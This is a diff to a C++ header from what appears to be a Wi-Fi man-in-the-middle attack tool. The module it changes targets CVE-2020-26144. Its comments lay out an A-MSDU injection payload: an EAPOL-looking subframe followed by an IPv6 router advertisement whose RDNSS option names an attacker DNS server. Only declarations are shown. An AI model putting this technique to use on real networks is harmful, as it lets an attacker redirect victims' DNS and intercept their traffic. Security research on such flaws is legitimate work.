@@ -1,6 +1,7 @@
 #pragma once
 #include <chrono>
-#include <tins/tins.h>
+#include <cstdint>
+#include <vector>
 #include "attacks/mc_mitm/mc_mitm.h"
 #include "config/RunStatus.h"
 #include "net_parser/mac_addr.h"
@@ -42,23 +43,10 @@ private:
     [[nodiscard]] bool is_trigger_frame(const frame_raw_t &raw) const;
     static void flip_amsdu_bit(frame_raw_t &raw);
     [[nodiscard]] size_t compute_watch_inner_size() const;
-    static uint16_t ip_checksum(const uint8_t *buf, size_t len);
     // --- CVE-2020-26144 helpers ---
     // Build complete A-MSDU frame payload:
     //   subframe1: EAPOL-looking header (first 8 bytes = AA AA 03 00 00 00 88 8E)
     //   subframe2: LLC/SNAP(IPv6) + IPv6 + ICMPv6 RA + RDNSS(attacker_dns_v6)
     [[nodiscard]] std::vector<uint8_t> build_amsdu_payload() const;
-    // Build ICMPv6 RA + RDNSS option bytes (without IPv6 header).
-    // Checksum is computed over pseudo-header.
-    static std::vector<uint8_t> build_icmpv6_ra(
-        const Tins::IPv6Address &src,
-        const Tins::IPv6Address &dst,
-        const Tins::IPv6Address &dns);
-    // Build A-MSDU subframe:  dest(6) + src(6) + length(2) + data + padding
-    static std::vector<uint8_t> build_subframe(
-        const MacAddr &dst,
-        const MacAddr &src,
-        const std::vector<uint8_t> &data,
-        bool last);
 };
 }
